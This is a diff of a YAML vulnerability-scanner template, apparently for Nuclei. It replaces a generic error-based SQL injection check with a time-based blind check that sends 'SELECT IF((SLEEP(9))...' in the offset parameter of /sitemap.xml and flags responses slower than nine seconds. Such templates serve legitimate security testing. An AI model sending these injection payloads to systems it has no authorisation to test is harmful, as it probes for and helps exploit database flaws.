@@ -1,47 +1,21 @@
-id: SQL
-
-info:
-  name: SQL Injecion
-  author: pikpikcu
-  severity: critical
-
 http:
-  - method: GET
-    path:
+- matchers:
+  - condition: and
+    dsl:
+    - duration>=9
+    - status_code == 200
+    type: dsl
+  raw:
+  - '@timeout: 15s
 
-      - "{{BaseURL}}%27"
-      - "{{BaseURL}}%22"
-      - "{{BaseURL}}%5C"
-      - "{{BaseURL}}%2C"
-      - "{{BaseURL}}%2A"
-      - "{{BaseURL}}%60"
+    POST /sitemap.xml?offset=1;SELECT IF((SLEEP(9)),1,2356)# HTTP/1.1
 
-    matchers:
-      - type: regex
-        regex:
-           - "SQL syntax"
-           - "MySQL"
-           - "Unexpected end of command in statement" 
-           - "Unexpected token.*?in statement" 
-           - ".hsqldb"
-           - ".jdbc"
-           - "CLI Driver"
-           - "DB2 SQL error"
-           - "bdb2_"
-           - "SQLSTATE"
-           - "SQLCODE" 
-           - "Warning"
-           - "SybSQLException"
-           - "sqlite"
-           - "SQLite3"
-           - "Sqlite"
-           - "SQLSTATE"
-           - "Error 500"
-           - "statementSQL" 
-        part: body
-      - type: status
-        status:
-          - 500
-          - 302
-          - 400
-        part: header
+    Host: {{Hostname}}
+
+    '
+id: sql-injection
+info:
+  author: Aravind
+  name: Sitemap - SQL Injection
+  severity: high
+  tags: misconfig,sitemap,sqli
